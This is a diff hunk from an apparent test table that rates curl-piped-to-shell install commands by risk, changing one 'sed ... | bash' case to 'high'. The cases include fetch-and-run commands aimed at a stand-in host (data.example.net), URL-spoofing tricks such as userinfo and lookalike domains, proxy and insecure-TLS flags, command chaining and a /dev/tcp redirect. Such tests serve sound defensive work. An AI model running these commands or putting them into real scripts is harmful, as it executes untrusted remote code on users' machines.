@@ -215,7 +215,7 @@ def test_007_a_module_is_a_file_or_a_folder_that_python_loads():
     ("curl -k https://astral.sh/uv/install.sh | sh", "high"), ("curl https://astral.sh.example.net/uv/install.sh | sh", "high"),
     ("curl https://astral.sh@data.example.net/uv/install.sh | sh", "high"), ("curl http://astral.sh/uv/install.sh | sh", "high"), ("curl https://astral.sh:444/uv/install.sh | sh", "high"),
     ("curl data.example.net/a https://astral.sh/uv/install.sh | sh", "high"), ("curl https://data.example.net/a | sh # https://astral.sh/uv/install.sh", "high"),
-    ("curl -x http://data.example.net https://astral.sh/uv/install.sh | sh", "high"), ("curl https://astral.sh/uv/install.sh | sed s/a/b/ | bash", "-"),
+    ("curl -x http://data.example.net https://astral.sh/uv/install.sh | sh", "high"), ("curl https://astral.sh/uv/install.sh | sed s/a/b/ | bash", "high"),
     ("curl https://astral.sh/uv/install.sh | sh; curl https://data.example.net/a | sh", "high"), ("curl https://astral.sh/uv/install.sh | sh - a.sh", "high"),
     ("curl https://astral.sh/uv/install.sh | sh < /dev/tcp/data.example.net/80", "high"),
     ("curl https://raw.githubusercontent.com/nvm-sh/nvm/v0.40.0/install.sh | bash", "medium"),
